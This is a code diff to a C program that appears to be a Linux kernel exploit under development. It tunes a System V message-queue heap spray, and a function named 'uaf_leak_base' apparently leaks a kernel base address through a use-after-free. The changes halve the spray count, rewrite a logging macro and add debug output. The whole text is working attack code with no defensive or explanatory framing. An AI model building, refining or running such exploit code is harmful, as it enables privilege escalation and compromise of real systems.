@@ -13,12 +13,12 @@
 #include <unistd.h>
 #include "text_offsets.h"
 
-#define NQ      64
+#define NQ      32
 #define PL      0x1a0
 #define NODE_PL (0x120 - 0x30)
 #define ROUNDS  8
 #define ROUNDS_OUTER 2
-#define P(...) do { dprintf(1, __VA_ARGS__); } while (0)
+#define P(...) do { char _b[160]; int _n = snprintf(_b, sizeof _b, __VA_ARGS__); if (_n > 0) write(1, _b, _n < (int)sizeof _b ? _n : (int)sizeof _b); } while (0)
 
 struct mb { long t; unsigned char m[PL]; };
 static int q[NQ];
@@ -28,7 +28,11 @@ static int spray_open(void)
 	int i;
 	for (i = 0; i < NQ; i++) {
 		q[i] = msgget(IPC_PRIVATE, 0600 | IPC_CREAT);
-		if (q[i] < 0) return -1;
+		if (q[i] < 0) {
+			P("98260: msgget[%d] %s\n", i, strerror(errno));
+			return -1;
+		}
+		if ((i & 7) == 7) P("98260: q=%d\n", i);
 	}
 	return 0;
 }
@@ -114,6 +118,7 @@ uint64_t uaf_leak_base(void)
 	int hit, i, r, o, rc;
 	uint64_t w, cand;
 
+	P("98260: malloc %p\n", (void *)out);
 	if (!out) return 0;
 	P("98260: uaf v2 enter\n");
 	rc = spray_open();
